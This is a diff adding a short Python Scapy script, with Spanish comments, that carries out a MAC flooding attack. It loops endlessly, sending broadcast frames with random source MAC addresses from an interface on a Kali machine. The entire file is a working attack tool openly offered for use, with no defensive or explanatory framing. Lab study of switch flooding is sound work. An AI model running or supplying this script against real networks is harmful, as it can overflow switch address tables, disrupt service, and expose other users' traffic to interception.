@@ -1,0 +1,23 @@
+#!/usr/bin/env python3
+from scapy.all import *
+import random
+import time
+
+iface = "eth0"   # Ajusta según tu interfaz en Kali
+
+def random_mac():
+    return ":".join(["%02x" % random.randint(0,255) for _ in range(6)])
+
+print("[*] Iniciando ataque MAC Flooding...")
+try:
+    while True:
+        src_mac = random_mac()
+        dst_mac = "ff:ff:ff:ff:ff:ff"
+        ether = Ether(src=src_mac, dst=dst_mac)
+        ip = IP(src="0.0.0.0", dst="255.255.255.255")
+        udp = UDP(sport=random.randint(1024,65535), dport=68)
+        pkt = ether/ip/udp
+        sendp(pkt, iface=iface, verbose=False)
+        time.sleep(0.01)
+except KeyboardInterrupt:
+    print("\n[*] Ataque detenido.")
